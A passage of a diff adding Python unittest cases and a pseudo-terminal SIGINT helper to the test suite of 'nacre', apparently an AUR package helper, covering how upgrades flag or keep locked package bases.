+            ["upgrade", "aur"], "d\ns\n", **broken
+        )
+        self.assertEqual(status, 0, output)
+        self.assertEqual(output.count(QUESTION), 2, output)
+        self.assertIn("diff.algorithm", output)
+        self.assertNotIn("no file changed", output)
+
+    def test_gate_flags_a_pkgname_from_another_base(self):
+        # `two` was locked in `old-base`; `pair` has no review base for it.
+        self.aur_setup({"one": False, "two": False})
+        moved = self.aur_commit("old-base", "1.0-1", pkgnames=["two"])
+        locked = self.aur_commit("pair", "1.0-1", pkgnames=["one", "two"])
+        self.aur_lock(
+            {
+                "one": self.entry("pair", locked, "1.0-1"),
+                "two": self.entry("old-base", moved, "1.0-1"),
+            }
+        )
+        self.aur_commit("pair", "1.1-1", pkgnames=["one", "two"])
+        result = self.run_nacre("upgrade", "aur", "--yes")
+        self.assertEqual(result.returncode, 0, result.stderr)
+        lines = [
+            line.strip()
+            for line in result.stderr.splitlines()
+            if line.strip().startswith("flags:")
+        ]
+        self.assertEqual(lines, ["flags: history"], result.stderr)
+
+    def test_gate_keeps_a_base_whose_files_git_cannot_read(self):
+        # The locked commit has no .SRCINFO, so Git cannot read it there.
+        self.aur_setup({"foo": False})
+        repo = self.aur / "foo.git"
+        subprocess.run(["git", "init", "-q", str(repo)], check=True)
+        (repo / "PKGBUILD").write_text("pkgver=1.0\n")
+        subprocess.run(["git", "-C", str(repo), "add", "--all"], check=True)
+        subprocess.run(
+            [
+                *("git", "-C", str(repo), "-c", "user.name=t"),
+                *("-c", "user.email=t@t", "commit", "-qm", "old"),
+            ],
+            check=True,
+        )
+        old = subprocess.run(
+            ["git", "-C", str(repo), "rev-parse", "HEAD"],
+            check=True,
+            capture_output=True,
+            text=True,
+        ).stdout.strip()
+        locked = {"foo": self.entry("foo", old, "1.0-1")}
+        self.aur_lock(locked)
+        self.aur_commit("foo", "1.1-1")
+        result = self.run_nacre("upgrade", "aur", "--yes")
+        self.assertEqual(result.returncode, 1, result.stderr)
+        self.assertIn("foo kept:", result.stderr)
+        self.assertNotIn("flags:", result.stderr)
+        self.assertEqual(self.aur_lock(), locked)
 
     def test_upgrade_system_goes_on_with_the_lock_when_the_aur_does_not_answer(self):
         self.aur_setup({"foo": False})
@@ -1426,6 +2150,51 @@ class NacreTests(unittest.TestCase):
         finally:
             os.close(master)
         return result.returncode, output.decode().replace("\r\n", "\n")
+
+    def run_nacre_interrupting(self, args, answers, marker, count, **env):
+        """Run nacre on a terminal with `answers` typed ahead. Once the output
+        holds `marker` `count` times, stop reading for a moment, so that nacre
+        blocks in a long write, then send SIGINT and read on."""
+        master, slave = pty.openpty()
+        process = subprocess.Popen(
+            [NACRE, *args],
+            env=(self.env | env),
+            stdin=slave,
+            stdout=slave,
+            stderr=slave,
+        )
+        os.close(slave)
+        os.write(master, answers.encode())
+        output = bytearray()
+        deadline = time.monotonic() + 10
+        sent = False
+        try:
+            while True:
+                if time.monotonic() > deadline:
+                    raise TimeoutError(output.decode(errors="replace"))
+                readable, _, _ = select.select([master], [], [], 0.2)
+                if readable:
+                    try:
+                        chunk = os.read(master, 65536)
+                    except OSError as error:
+                        if error.errno != errno.EIO:
+                            raise
+                        break
+                    if not chunk:
+                        break
+                    output.extend(chunk)
+                if not sent and output.count(marker) >= count:
+                    time.sleep(0.5)
+                    process.send_signal(signal.SIGINT)
+                    sent = True
+            status = process.wait(timeout=10)
+        finally:
+            if process.poll() is None:
+                process.kill()
+                process.wait()
+            os.close(master)
+        self.assertTrue(sent, output.decode(errors="replace"))
+        return status, output.decode().replace("\r\n", "\n")
 
     def runner_install(self):
         env = self.prepare_install()
